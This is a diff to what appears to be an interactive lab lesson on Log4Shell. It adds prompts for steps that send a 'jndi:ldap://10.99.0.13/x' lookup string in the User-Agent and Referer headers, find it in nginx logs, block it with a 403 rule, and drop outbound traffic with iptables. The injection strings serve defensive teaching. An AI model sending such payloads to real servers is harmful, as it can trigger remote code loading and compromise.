@@ -37,6 +37,7 @@ target_connections:
     to: web-01
     kind: command
     label: "Introduce yourself strangely"
+    ask: "From visitor-01, visit web-01, and call your browser `jndi:ldap://10.99.0.13/x`."
     command: "curl -A 'jndi:ldap://10.99.0.13/x' http://web-01/"
     match: '^curl\b.*jndi.*web-01'
     expect: 'Hello'
@@ -45,6 +46,7 @@ target_connections:
     to: web-01
     kind: command
     label: "Find the card in the log"
+    ask: "On web-01, look for `jndi` in `/var/log/nginx/access.log`."
     command: "grep jndi /var/log/nginx/access.log"
     match: 'grep\b.*jndi.*access\.log'
     expect: '10\.10\.0\.99.*jndi'
@@ -53,6 +55,7 @@ target_connections:
     to: web-01
     kind: command
     label: "Block such cards"
+    ask: "Return 403 if `$http_user_agent` contains `jndi`. Test and reload."
     command: "sudo sed -i 's/default_type text.plain;/& if ($http_user_agent ~* \"jndi\") { return 403; }/' /etc/nginx/conf.d/site.conf; sudo nginx -t && sudo systemctl reload nginx"
     match: '(sed|nano|vim?|tee)\b.*site\.conf'
     about: "A *virtual patch*. It doesn't repair the program, but buys time until the new version is there."
@@ -61,15 +64,17 @@ target_connections:
     after: 3
     kind: command
     label: "Try again"
+    ask: "From visitor-01, try it again."
     command: "curl -A 'jndi:ldap://10.99.0.13/x' http://web-01/"
     match: '^curl\b.*jndi.*web-01'
     expect: '403'
-    about: "403."
+    about: "403. The card is refused before the program writes it down."
   - from: visitor-01
     to: web-01
     after: 3
     kind: command
     label: "Be cleverer"
+    ask: "There are other fields that get logged. Put the same text into the header `Referer`."
     command: "curl -H 'Referer: jndi:ldap://10.99.0.13/x' http://web-01/"
     match: '^curl\b.*Referer.*jndi.*web-01'
     expect: 'Hello'
@@ -78,6 +83,7 @@ target_connections:
     to: web-01
     kind: command
     label: "Close the way out as well"
+    ask: "You'll never find every trick. So close the way out: drop everything to 10.99.0.0/24."
     command: "sudo iptables -A OUTPUT -d 10.99.0.0/24 -j DROP"
     match: 'iptables\b.*OUTPUT.*10\.99\.0\.\S*.*(DROP|REJECT)'
     about: "Even if a program obeys, it can't fetch anything. Servers that may only go out where they must were hardly affected in 2021. And then: install the new version, today."
@@ -86,7 +92,8 @@ target_connections:
     after: 6
     kind: command
     label: "Check on normal visitors"
+    ask: "Fetch the page as an ordinary visitor."
     command: "curl http://web-01/"
     match: '^curl\b(?!.*jndi).*web-01'
     expect: 'Hello'
-    about: "All fine."
+    about: "All fine. A ban that also hits normal visitors would only be another outage."
